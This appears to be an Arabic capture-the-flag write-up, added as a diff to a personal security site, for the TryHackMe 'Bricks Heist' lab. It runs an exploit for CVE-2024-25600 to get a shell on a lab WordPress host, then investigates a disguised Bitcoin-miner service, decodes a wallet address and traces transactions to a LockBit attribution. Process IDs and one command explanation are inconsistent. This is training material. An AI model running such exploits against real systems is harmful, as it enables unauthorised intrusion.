+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>(kali㉿kali)-[~/Desktop/bricks-heist]
+└─$ python ft7-bricks-exploit.py -u https://bricks.thm
+[*] Nonce found: 8c3186de66
+[+] https://bricks.thm is vulnerable to CVE-2024-25600. Command 
+output: apache
+[!] Shell is ready, please type your commands UwU
+#id
+uid=1001(apache) gid=1001(apache) groups=1001(apache) 
+
+# whoami
+apache 
+
+# uname -a
+Linux ip-10-114-177-111 5.15.0-1056-aws #61~20.04.1-Ubuntu SMP Wed Mar 13 17:40:41 UTC 2024 x86_64 x86_64 x86_64 GNU/Linux 
+
+# hostname
+ip-10-114-177-111 
+
+# pwd
+/data/www/default 
+
+# ls
+650c844110baced87e1606453b93f22a.txt
+index.php
+kod
+license.txt
+phpmyadmin
+readme.html
+wp-activate.php
+wp-admin
+wp-blog-header.php
+wp-comments-post.php
+wp-config-sample.php
+wp-config.php
+wp-content
+wp-cron.php
+wp-includes
+wp-links-opml.php
+wp-load.php
+wp-login.php
+wp-mail.php
+wp-settings.php
+wp-signup.php
+wp-trackback.php
+xmlrpc.php  
+# cat /data/www/default/650c844110baced87e1606453b93f22a.txt
+THM{fl46_650c844110baced87e1606453b93f22a}</code></pre></section>
+        <p>وهنا كانت اجابة السؤال الاول داخل ملف : <strong>650c844110baced87e1606453b93f22a.txt<br><br>بعد الحصول على موطئ لاقدامنا داخل الخادم سنبدا في استكشاف العمليات على النظام وتحديد العمليات النشطة وتحديدا العملية المشؤلة عن نشاط التعدين للبتكوين وتتبع مسار انتقال الاموال لكن علينا اولا تحديد عنوان المحفظة </strong></p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code># ps -eo pid,ppid,user,%cpu,%mem,etime,args --sort=-%cpu | head -n 20
+
+PID    PPID USER     %CPU %MEM     ELAPSED COMMAND
+   2660    1292 apache   66.7 10.2       54:25 /usr/local/apache/bin/httpd -k start
+   1252     878 mysql     4.7  7.1    01:04:26 /usr/local/mysql/bin/mysqld --basedir=/usr/local/mysql --datadir=/usr/local/mysql/data --plugin-dir=/usr/local/mysql/lib64/plugin --user=mysql --log-error=/usr/local/mysql/data/mysql-error.log --open-files-limit=2048 --pid-file=/usr/local/mysql/data/mysql.pid --socket=/tmp/mysql.sock --port=3306
+   2322       1 ubuntu    0.3  2.3    01:03:55 /usr/bin/python3 /usr/bin/update-manager --no-update --no-focus-on-map
+      1       0 root      0.1  0.3    01:05:10 /sbin/init
+   1690    1689 lightdm   0.1  1.1    01:04:16 /usr/sbin/slick-greeter
+   2973    2972 root      0.1  0.7       03:18 /lib/NetworkManager/nm-inet-dialog
+      2       0 root      0.0  0.0    01:05:10 [kthreadd]
+      3       2 root      0.0  0.0    01:05:10 [rcu_gp]
+      4       2 root      0.0  0.0    01:05:10 [rcu_par_gp]
+      5       2 root      0.0  0.0    01:05:10 [slub_flushwq]
+      6       2 root      0.0  0.0    01:05:10 [netns]
+      8       2 root      0.0  0.0    01:05:10 [kworker/0:0H-events_highpri]
+     10       2 root      0.0  0.0    01:05:10 [mm_percpu_wq]
+     11       2 root      0.0  0.0    01:05:10 [rcu_tasks_rude_]
+     12       2 root      0.0  0.0    01:05:10 [rcu_tasks_trace]
+     13       2 root      0.0  0.0    01:05:10 [ksoftirqd/0]
+     14       2 root      0.0  0.0    01:05:10 [rcu_sched]
+     15       2 root      0.0  0.0    01:05:10 [migration/0]
+     16       2 root      0.0  0.0    01:05:10 [idle_inject/0] 
+
+#المخرجات تؤكد أن عملية httpd تستهلك نحو 66.7% من المعالج، لكننا لم نثبت بعد أنها  برنامج التعدين. لنحدد العمليات التي بدأت من مجلدات غير معتادة، ثم نربطها بالخدمة  الصحيحة.
+ظهر ايضا اسم nm-inet-dialog في عمليتين جديدتين، إحداهما تعمل بصلاحيات root، والأخرى ابن لها.
+</code></pre></section>
+        <p>عند ظهور shell، تحقق من السياق قبل الانتقال:</p>
+        <ul class="ctf-report-list">
+        <li>ما المستخدم الحالي؟</li>
+        <li>ما المجلد الحالي؟</li>
+        <li>هل الناتج صادر من الهدف الصحيح؟</li>
+        <li>هل الأمر قرائي أم يغيّر النظام؟</li>
+        <p>هذه الأسئلة تمنع تفسير استجابة من جهاز الهجوم على أنها دليل من الجهاز المستهدف.
+<strong>الخطوة التالية: فحص العملية الأب :</strong></p>
+        </ul>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>ps -p 3061 -o pid,ppid,user,stat,lstart,etime,args
+PID    PPID USER     STAT                  STARTED     ELAPSED COMMAND
+   3061       1 root     Ss   Sat Oct 10 22:40:39 2026       03:42 /lib/NetworkManager/nm-inet-dialog
+   
+   هذه النتيجة تعطينا دليلًا جديدًا يستحق الفحص.
+   - المستخدم: root، أي أن العملية تعمل بصلاحيات إدارية.
+- العملية الأب: 1، وهي systemd في هذا النظام؛ وهذا يعني أن العملية مرتبطة بمسار تشغيل النظام، لكنه لا يثبت وحده كيف بدأت.
+- المسار: /lib/NetworkManager/nm-inet-dialog.
+- مدة التشغيل: نحو 3 دقائق و42 ثانية عند أخذ هذه النتيجة.
+اسم nm-inet-dialog والمسار الظاهر يوحيان بأنه يحاول الظهور كأحد مكونات إدارة الشبكة.</code></pre></section>
+        <p><strong><code> و من مخرجات systemctl status:حصلنا على المعلومات التالية </code></strong></p>
+        <table header-row="true">
+        <tr>
+        <td>العنصر</td>
+        <td>النتيجة</td>
+        <td>دلالته</td>
+        </tr>
+        <tr>
+        <td>اسم الخدمة</td>
+        <td><code>ubuntu.service</code></td>
+        <td>وحدة خدمة في systemd</td>
+        </tr>
+        <tr>
+        <td>الوصف</td>
+        <td><code>TRYHACK3M</code></td>
+        <td>وصف مرتبط بالمختبر</td>
+        </tr>
+        <tr>
+        <td>الحالة</td>
+        <td><code>active (running)</code></td>
+        <td>الخدمة تعمل حاليًا</td>
+        </tr>
+        <tr>
+        <td>ملف تعريف الخدمة</td>
+        <td><code>/etc/systemd/system/ubuntu.service</code></td>
+        <td>ملف إعداد الخدمة</td>
+        </tr>
+        <tr>
+        <td>العملية الرئيسية</td>
+        <td><code>3076 (nm-inet-dialog)</code></td>
+        <td>العملية التي تشغّلها الخدمة</td>
+        </tr>
+        <tr>
+        <td>العملية التابعة</td>
+        <td><code>3077</code></td>
+        <td>عملية إضافية مرتبطة بالخدمة</td>
+        </tr>
+        </table>
+        <p>ثبت الآن أن <code>ubuntu.service</code> تشغّل العملية <code>nm-inet-dialog</code>. كما أن الوصف <code>TRYHACK3M</code> ومسار العملية الذي يشبه مكوّنًا لإدارة الشبكة يستحقان التحقيق. لكننا لم نفحص بعد محتوى ملف إعداد الخدمة أو الملف التنفيذي نفسه الذي من خلالها سنربط إعداد الخدمة بالعملية التي رصدناها، ثم ننتقل إلى التحقيق في ملف سجل التعدين.</p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>cat /etc/systemd/system/ubuntu.service
+[Unit]
+Description=TRYHACK3M
+
+[Service]
+Type=simple
+ExecStart=/lib/NetworkManager/nm-inet-dialog
+Restart=on-failure
+
+[Install]
+WantedBy=multi-user.target
+
+
+الخدمة تشغّل الملف nm-inet-dialog، وقد تأكد ارتباطهما من مخرجات systemctl status وملف الإعداد. هذا دليل قوي على مصدر تشغيل العملية، لكنه لا يكشف وحده سلوك الملف أو محتواه.</code></pre></section>
+        <p>داخل الشيل نقوم بتنفيذ : </p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>
+£ ls -la /lib/NetworkManager/
+total 8656
+drwxr-xr-x   6 root root    4096 Apr  8  2024 .
+drwxr-xr-x 148 root root   12288 Nov  1  2025 ..
+drwxr-xr-x   2 root root    4096 Feb 27  2022 VPN
+drwxr-xr-x   2 root root    4096 Apr  3  2024 conf.d
+drwxr-xr-x   5 root root    4096 Feb 27  2022 dispatcher.d
+-rw-r--r--   1 root root   66376 Nov  5  2025 inet.conf
+-rwxr-xr-x   1 root root   14712 Feb 16  2024 nm-dhcp-helper
+-rwxr-xr-x   1 root root   47672 Feb 16  2024 nm-dispatcher
+-rwxr-xr-x   1 root root  843048 Feb 16  2024 nm-iface-helper3
+-rwxr-xr-x   1 root root 6948448 Apr  8  2024 nm-inet-dialog
+-rwxr-xr-x   1 root root  658736 Feb 16  2024 nm-initrd-generator
+-rwxr-xr-x   1 root root   27024 Mar 11  2020 nm-openvpn-auth-dialog
+-rwxr-xr-x   1 root root   59784 Mar 11  2020 nm-openvpn-service
+-rwxr-xr-x   1 root root   31032 Mar 11  2020 nm-openvpn-service-openvpn-helper
+-rwxr-xr-x   1 root root   51416 Nov 27  2018 nm-pptp-auth-dialog
+-rwxr-xr-x   1 root root   59544 Nov 27  2018 nm-pptp-service
+drwxr-xr-x   2 root root    4096 Nov 27  2021 system-connections 
+
+£ cd  /lib/NetworkManager/ 
+£ strings -a /lib/NetworkManager/inet.conf | head -n 40
+=======================================================================================
+ID: 5757314e65474e5962484a4f656d787457544e424e574648555446684d3070735930684b616c70555a7a566b52335276546b686b65575248647a525a57466f77546b64334d6b347a526d685a6255313459316873636b35366247315a4d304531595564476130355864486c6157454a3557544a564e453959556e4a685246497a5932355363303948526a4a6b52464a7a546d706b65466c525054303d
+2024-04-08 10:46:04,743 [*] confbak: Ready!
+2024-04-08 10:46:04,743 [*] Status: Mining!
+2024-04-08 10:46:08,745 [*] Miner()
+2024-04-08 10:46:08,745 [*] Bitcoin Miner Thread Started
+2024-04-08 10:46:08,745 [*] Status: Mining!
+2024-04-08 10:46:10,747 [*] Miner()
+2024-04-08 10:46:12,748 [*] Miner()
+2024-04-08 10:46:14,751 [*] Miner()
+2024-04-08 10:46:16,753 [*] Miner()
+2024-04-08 10:46:18,755 [*] Miner()
+2024-04-08 10:46:20,757 [*] Miner()
+2024-04-08 10:46:22,760 [*] Miner()
+2024-04-08 10:46:24,762 [*] Miner()
+ID: 5757314e65474e5962484a4f656d787457544e424e574648555446684d3070735930684b616c70555a7a566b52335276546b686b65575248647a525a57466f77546b64334d6b347a526d685a6255313459316873636b35366247315a4d304531595564476130355864486c6157454a3557544a564e453959556e4a685246497a5932355363303948526a4a6b52464a7a546d706b65466c525054303d
+2024-04-08 10:48:04,647 [*] confbak: Ready!
+2024-04-08 10:48:04,648 [*] Status: Mining!
+2024-04-08 10:48:08,649 [*] Miner()
+2024-04-08 10:48:08,649 [*] Bitcoin Miner Thread Started
+2024-04-08 10:48:08,649 [*] Status: Mining!
+2024-04-08 10:48:10,651 [*] Miner()
+2024-04-08 10:48:12,653 [*] Miner()
+هذه أول نقطة وصلنا فيها إلى دليل مباشر على نشاط التعدين، وليس مجرد اشتباه مبني على استهلاك المعالج.
+1. تحليل ما اكتشفناه
+من مخرجات strings للملف /lib/NetworkManager/inet.conf:
+- Status: Mining! — يشير مباشرةً إلى حالة التعدين.
+- Bitcoin Miner Thread Started — يشير إلى بدء خيط تنفيذ خاص بالتعدين.
+- Miner() — يتكرر في السجل، بما يتوافق مع نشاط التعدين.
+- 2024-04-08 — التاريخ الظاهر في السجلات المعروضة.
+- ID: 5757... — قيمة طويلة مرمّزة نحتاج إلى تحليلها قبل تحديد معناها.
+ لدينا الآن دليل قوي على أن inet.conf يحتوي على سجلات مرتبطة بالتعدين. لكننا لم نحدد بعد عنوان المحفظة، ولا ينبغي اعتبار قيمة ID عنوان محفظة قبل فك ترميزها وفحص الناتج.</code></pre></section>
+        <h2>الخطوة التالية: فك ترميز قيمة ID</h2>
+        <p>القيمة التي تبدأ بـ <code>ID:</code> تبدو مرمّزة باستخدام Hexadecimal (النظام الست عشري)، ويبدو أن الناتج قد يكون نصًا بترميز آخر مثل Base64</p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>echo '5757314e65474e5962484a4f656d787457544e424e574648555446684d3070735930684b616c70555a7a566b52335276546b686b65575248647a525
+a57466f77546b64334d6b347a526d685a6255313459316873636b35366247315a4d304531595564476130355864486c6157454a3557544a564e453959556e4a
+685246497a5932355363303948526a4a6b52464a7a546d706b65466c525054303d' | xxd -r -p
+
+WW1NeGNYbHJOemxtWTNBNWFHUTFhM0psY0hKalpUZzVkR3RvTkhkeWRHdzRZWFowTkd3Mk4zRmhZbU14Y1hsck56bG1ZM0E1YUdGa05XdHlaWEJ5WTJVNE9YUnJhRFIzY25Sc09HRjJkRFJzTmpkeFlRPT0=
+
+الناتج يؤكد أن الأمر الأول نجح: حوّلنا قيمة ID من Hexadecimal (النظام الست عشري) إلى نص، لكن النص الناتج يبدو أنه مُرمّز مرة أخرى باستخدام Base64.</code></pre></section>
+        <p>الخطوة التالية: فك ترميز Base64</p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code> echo 'WW1NeGNYbHJOemxtWTNBNWFHUTFhM0psY0hKalpUZzVkR3RvTkhkeWRHdzRZWFowTkd3Mk4zRmhZbU14Y1hsck56bG1ZM0E1YUdGa05XdHlaWEJ5WTJVNE9
+YUnJhRFIzY25Sc09HRjJkRFJzTmpkeFlRPT0=' | base64 -d
+YmMxcXlrNzlmY3A5aGQ1a3JlcHJjZTg5dGtoNHdydGw4YXZ0NGw2N3FhYmMxcXlrNzlmY3A5aGFkNWtyZXByY2U4OXRraDR3cnRsOGF2dDRsNjdxYQ==
+
+الناتج ما زال نصًا مُرمّزًا بـ Base64؛ إذ ينتهي بـ ==، وهذا مؤشر شائع على ترميز Base64، وليس دليلًا كافيًا وحده على محتواه النهائي.
+لاحظ أن النص بعد فك الترميز يبدأ بـ YmMxcXlr...، ويبدو أن لدينا طبقة ترميز إضافية.
+========================================================================================
+
+ echo 'YmMxcXlrNzlmY3A5aGQ1a3JlcHJjZTg5dGtoNHdydGw4YXZ0NGw2N3FhYmMxcXlrNzlmY3A5aGFkNWtyZXByY2U4OXRraDR3cnRsOGF2dDRsNjdxYQ==' |
+ base64 -d
+bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qabc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa 
+
+
+ممتاز، وصلنا إلى سلسلة تشبه عنوان محفظة Bitcoin، لكن هناك ملاحظة مهمة: الناتج يحتوي على عنوانين ملتصقين ببعضهما، وليس عنوانًا واحدًا واضحًا.</code></pre></section>
+        <h2>الخطوة التالية: استخراج عنوان المحفظة المحتمل</h2>
+        <p>من الناتج السابق، لدينا سلسلتان ملتصقتان. لنفحص كل واحدة على حدة باستخدام مكتبة Python القياسية، دون تثبيت أدوات إضافية.
+سننفذ الأمر التالي في جلسة المختبرعلى كالي لينكس :</p>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">python</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>python3 -c &quot;import re; s='bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qabc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa'; print('\n'.join(f'{i}: {x} (length={len(x)})' for i,x in enumerate(re.findall(r'bc1[a-z0-9]+',s),1)))&quot;
+
+هذا الأمر يعمل على جهازك المحلي، وليس على الهدف:
+- len(s) يحسب طول النص.
+- s[:42] يعرض أول 42 حرفًا.
+- s[42:] يعرض بقية النص.
+--------------------------------------------------------------------------------------
+
+85
+bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qa
+bc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa 
+
+صبح لدينا مرشحان منفصلان، لكن ظهرت مشكلة مهمة: العنوانان يحتويان على اختلاف في حرف واحد تقريبًا، ولا ينبغي اختيار أحدهما بالتخمين.
+- المرشح الأول: bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qa
+- المرشح الثاني: bc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa
+</code></pre></section>
+        <h2>الخطوة التالية: التحقق من عنوان المحفظة</h2>
+        <p><strong>وفق معيار Bitcoin المعروف باسم BIP-173، يتضمن عنوان Bech32 قيمة تحقق (Checksum) تساعد على اكتشاف الأخطاء في العنوان ولدينا الان عنوانين مرشحين </strong>
+افتح مستكشف Bitcoin العام  <a href="https://mempool.space/" target="_blank" rel="noopener noreferrer">https://mempool.space/</a>   وابحث عن العنوان أعلاه. لا تحتاج إلى تسجيل الدخول أو ربط محفظتك ثم انظر هل يعرض المستكشف العنوان من دون اي  خطا ام لا:</p>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-06.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 6 من المصدر.</figcaption></figure>
+        <aside class="ctf-callout">
+        <p>	ممتاز، الصورة تعرض صفحة العنوان في مستكشف Bitcoin، ولدينا الآن دليل من مصدر خارجي مستقل عن ملف التعدين الذي فحصناه داخل مختبر TryHackMe.</p>
+        </aside>
+        <h2><strong>تحليل ما يظهر في الصورة</strong></h2>
+        <table header-row="true">
+        <tr>
+        <td>الحقل</td>
+        <td>النتيجة الظاهرة</td>
+        </tr>
+        <tr>
+        <td>نوع العنوان</td>
+        <td><code>P2WPKH</code>، وهو نوع من عناوين SegWit الأصلية</td>
+        </tr>
+        <tr>
+        <td>الرصيد المؤكد الحالي</td>
+        <td><code>0 BTC</code></td>
+        </tr>
+        <tr>
+        <td>إجمالي ما استُقبل</td>
+        <td><code>15.53073303 BTC</code></td>
+        </tr>
+        <tr>
+        <td>المخرجات غير المصروفة (UTXOs)</td>
+        <td><code>0</code></td>
+        </tr>
+        <tr>
+        <td>عدد المعاملات</td>
+        <td>تظهر الصفحة 8 معاملات من 8</td>
+        </tr>
+        </table>
+        <p>الرصيد الحالي صفر، لكن إجمالي ما استُقبل تاريخيًا يزيد على 15.53 BTC. هذان الرقمان لا يتعارضان؛ فقد تكون العملات قد أُرسلت لاحقًا إلى عناوين أخرى.
+كما أن <code>P2WPKH</code> يصف نوع العنوان، وليس هوية مالكه. ولا تكفي هذه الصفحة وحدها لنسب المحفظة إلى شخص أو مجموعة محددة.</p>
+        <h2>نكمل التحقيق: تتبّع المعاملة إلى محفظة أخرى</h2>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-07.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 7 من المصدر.</figcaption></figure>
+        <aside class="ctf-callout">
+        <p>	فتحنا تفاصيل المعاملات، ثم انتقلنا إلى عناوين ظهرت في مخرجاتها. ومن العناوين التي فحصناها:</p>
+        <ul class="ctf-report-list">
+        <li><code>bc1q4fpp8enq8ygnh4fkcpuchjrlcpzqtvkuemt30d</code></li>
+        <li><code>bc1qeue3ctapy2qqpuk3zxl98ez0tt7tzfn7gvhshs</code></li>
+        <li><code>bc1qvjej32fvyryrhgjwqd2cjs364mpsdl9jdzzmsj</code></li>
+        <li><code>bc1q00wyqj6t3e6x775qvawuwvycy0yc9mu5sufd9q</code></li>
+        <li><code>bc1q7d9uqrx5rqf9zzadzzkcfpjyy2r4uq5k5xw696</code></li>
+        <li><code>bc1qgv46vtnnqyplqvutuksxc8r2jym03eg8hdf0kj&lt;br&gt; </code>  تم تتبع حركة الاموال خصوصا التحويلات كبيرة الحجم ومن محفظة الى محفظة تم الاتي:</li>
+        </ul>
+        </aside>
+        <h3>— الوصول إلى عنوان ذي نشاط كبير</h3>
+        <p>تابعت أيضًا العنوان:   <code>1NqCDxhDjnD9zKAWHFN3TxRFcLfQRGCJFH</code>
+وكانت البيانات التي أرسلتها تشير إلى:</p>
+        <ul class="ctf-report-list">
+        <li>إجمالي مستلم يقارب <code>589.68730189 BTC</code>.</li>
+        <li>رصيد حالي يساوي صفرًا.</li>
+        <li>عدد معاملات يبلغ <code>394</code>.</li>
+        </ul>
+        <blockquote>فحص العنوان الحاسم في مسار التحقيق</blockquote>
+        <p>انتقلنا إلى العنوان: <code>bc1q5jqgm7nvrhaw2rh2vk0dk8e4gg5g373g0vz07r</code>
+وكانت بيانات مستكشف البلوكشين  كالتالي:</p>
+        <table header-row="true">
+        <tr>
+        <td>المؤشر</td>
+        <td>القيمة</td>
+        </tr>
+        <tr>
+        <td>إجمالي الأموال المستلمة</td>
+        <td>11.44685655 BTC</td>
+        </tr>
+        <tr>
+        <td>إجمالي الأموال المرسلة</td>
+        <td>11.44684655 BTC</td>
+        </tr>
+        <tr>
+        <td>الرصيد المتبقي</td>
+        <td>0.00001000 BTC</td>
+        </tr>
+        <tr>
+        <td>عدد المعاملات</td>
+        <td>5</td>
+        </tr>
+        </table>
+        <p>ركزنا على معاملتين بتاريخ 27 مارس 2023:</p>
+        <ul class="ctf-report-list">
+        <li>المعاملة <code>63ad91b4120757e2b4f94a1a50c16352e972c1c0bae5431e7a6f0f3fc9ea91be</code>، التي أظهرت وصول <code>11.44672000 BTC</code> إلى العنوان.</li>
+        <li>المعاملة <code>50a89a628a6620216dca19f1221c138982601810fd60677ac7612a01999ae028</code>، التي أظهرت انتقال <code>11.44672000 BTC</code> منه إلى مخرجين.</li>
+        <p>هذا أعطانا مسارًا ماليًا يمكن تتبّعه، لكنه لم يكن كافيًا وحده لإثبات اسم المجموعة.  لذلك بمنا ب الخطوة التالية </p>
+        </ul>
+        <h3>— التحقق من سجل OFAC الرسمي</h3>
+        <p>بحثنا عن عنوان Bitcoin في موقع مكتب مراقبة الأصول الأجنبية الأمريكي:
+OFAC — Office of Foreign Assets Control    <a href="https://ofac.treasury.gov/recent-actions/20240220" target="_blank" rel="noopener noreferrer">https://ofac.treasury.gov/recent-actions/20240220</a>
+مع بعض البحث وجدنا عنوان المحفظة مذكور في وثاق حكومية امريكية وارتبط  العنوان المذكور باسم مجموعة Lookbit</p>
+        <figure class="ctf-report-figure"><figcaption>لقطة التحقق من سجل OFAC: <a href="https://ofac.treasury.gov/recent-actions/20240220" target="_blank" rel="noopener noreferrer">السجل الرسمي بتاريخ 20 فبراير 2024</a>.</figcaption></figure>
+        <h3>خريطة سير التحقيق حتى الان :</h3>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">mermaid</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>flowchart TD
+  A[&quot;نطاق مختبر مصرح&quot;] --&gt; B[&quot;استطلاع وخدمات الويب&quot;]
+  B --&gt; C[&quot;WordPress و Bricks 1.9.5&quot;]
+  C --&gt; D[&quot;CVE-2024-25600 ثم وصول محدود&quot;]
+  D --&gt; E[&quot;ملف الويب والعملية المشبوهة&quot;]
+  E --&gt; F[&quot;خدمة systemd و inet.conf&quot;]
+  F --&gt; G[&quot;Hex ثم Base64 ثم Base64&quot;]
+  G --&gt; H[&quot;عنوان Bitcoin وسجل المعاملات&quot;]
+  H --&gt; I[&quot;مطابقة OFAC ثم LockBit&quot;]</code></pre></section>
+        <p>وهكذا تم الانتهاء من غرفة  :TryHack3M: Bricks Heist</p>
+        <ol class="ctf-report-list">
+        <li>رصدنا تطبيق الويب وإصداراته في المختبر.</li>
+        <li>ربطنا البيئة بثغرة Bricks Builder المعروفة.</li>
+        <li>وصلنا إلى الخادم وفحصنا مؤشرات نشاط مشبوه.</li>
+        <li>حللنا ملفًا غير مقروء مباشرة وفككنا ترميز بياناته.</li>
+        <li>تتبعنا عنوان Bitcoin عبر معاملات متعددة.</li>
+        <li>توقفنا عن ملاحقة العناوين الكثيرة التي لا تضيف دليلًا حاسمًا.</li>
+        <li>انتقلنا إلى عنوان ذي صلة، ثم تحققنا من الإسناد عبر سجل رسمي.</li>
+        <p>كانت النتيجة النهائية التي توصلنا إليها هي:</p>
+        </ol>
+        <h2><strong>LockBit</strong></h2>
+        <p>مجموعة إجرامية مرتبطة بهجمات الفدية (Ransomware)، وهي اسم المجموعة التي حددناها في نهاية تحدي Bricks Heist</p>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-09.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 9 من المصدر.</figcaption></figure>
+        <p></p>
+      </div>
+      <footer class="ctf-report-end"><a href="../writeups.html#section-thm" class="btn-primary"><i class="fa-solid fa-arrow-right"></i> كل تقارير TryHackMe</a></footer>
+    </article>
+  </main>
+  <footer class="footer"><div class="footer-content">
+    <div class="footer-logo">Ft7y<span>.Sec</span></div>
+    <div class="footer-links">
+      <a href="../index.html#home">الرئيسية</a><a href="../pentest.html">اختبار الاختراق</a><a href="../appsec.html">أمن التطبيقات</a><a href="../automation.html">البرمجة والأتمتة</a><a href="../systems-labs.html">الأنظمة والمعامل</a><a href="../writeups.html">CTF Write-ups</a>
+    </div>
+    <p>© 2026 Ft7y.Sec. جميع الحقوق محفوظة.</p>
+  </div></footer>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/aos/2.3.4/aos.js"></script>
+  <script src="../script.js?v=20261010-night-sky"></script>
+  <script src="../assets/js/market-ticker.js?v=20261010-glass" defer></script>
+</body>
+</html>
